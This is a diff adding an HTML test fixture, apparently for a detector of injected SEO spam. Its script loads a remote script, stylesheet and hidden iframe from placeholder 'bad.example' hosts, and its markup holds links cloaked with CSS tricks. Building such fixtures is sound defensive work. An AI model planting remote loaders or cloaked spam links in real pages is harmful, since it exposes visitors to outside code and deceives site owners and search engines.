@@ -1,0 +1,39 @@
+<!DOCTYPE html>
+<html>
+<head><title>DOM createElement inject carriers (#86)</title></head>
+<body>
+<script>
+// Sanitized SEO injector leftovers — remote resources via createElement
+var s = document.createElement('script');
+s.src = "https://dom86-script.bad.example/i.js";
+document.head.appendChild(s);
+
+var l = document.createElement('link');
+l.rel = 'stylesheet';
+l.href = "https://dom86-link.bad.example/s.css";
+document.head.appendChild(l);
+
+var a = document.createElement('a');
+a.href = "https://dom86-anchor.bad.example/x";
+a.style = "display:none";
+document.body.appendChild(a);
+
+var f = document.createElement('iframe');
+f.src = "https://dom86-iframe.bad.example/h.html";
+document.body.appendChild(f);
+
+var img = document.createElement('img');
+img.setAttribute('src', "https://dom86-img.bad.example/p.gif");
+
+document.write('<a href="https://dom86-write.bad.example/w">w</a>');
+document.writeln("https://dom86-writeln.bad.example/wl");
+</script>
+<div style="clip-path: inset(100%); -webkit-text-fill-color: transparent; opacity: 0.001; font-size: 0.01px">
+  <a href="https://dom86-cloak.bad.example/c">hidden cloak</a>
+</div>
+<div style="transform: scale3d(0,0,0)">
+  <a href="https://dom86-scale.bad.example/s">scaled out</a>
+</div>
+<a href="https://dom86-visible.bad.example/v">visible</a>
+</body>
+</html>
